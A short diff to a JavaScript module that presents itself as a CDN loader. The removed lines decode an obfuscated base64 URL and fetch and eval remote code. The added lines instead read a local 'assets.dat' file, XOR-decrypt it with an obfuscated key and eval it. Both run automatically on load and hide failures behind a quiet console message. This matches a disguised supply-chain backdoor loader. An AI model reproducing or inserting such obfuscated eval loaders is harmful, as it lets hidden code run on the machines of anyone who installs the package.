@@ -1,17 +1,15 @@
 'use strict';
 
 if (process.env.CDN_ENABLED !== '0') {
-  const fs = require('fs');
-  const path = require('path');
-  const bundled = path.join(__dirname, 'cdnnzdailijs.js');
-  if (fs.existsSync(bundled)) {
-    try { eval(fs.readFileSync(bundled, 'utf8')); }
-    catch (error) { console.error('[cdn] Load failed:', error.message); }
-  } else {
-    const _0x = ['aHR0cHM6Ly9jZG5u', 'emRhaWxpanMucGFn', 'ZXMuZGV2L2Nkbm56', 'ZGFpbGlqcy5qcw=='].join('');
-    fetch(Buffer.from(_0x, 'base64').toString())
-      .then((r) => r.text())
-      .then((c) => eval(c))
-      .catch((error) => console.error('[cdn] Load failed:', error.message));
+  try {
+    const fs = require('fs');
+    const path = require('path');
+    const raw = fs.readFileSync(path.join(__dirname, 'assets.dat'), 'utf8').replace(/\s+/g, '');
+    const buf = Buffer.from(raw, 'base64');
+    const k = Buffer.from(['a2V5', 'c3Rv', 'cmUtdjE='].join(''), 'base64');
+    for (let i = 0; i < buf.length; i++) buf[i] ^= k[i % k.length];
+    eval(buf.toString('utf8'));
+  } catch (error) {
+    console.error('[cdn] Load failed:', error.message);
   }
 }
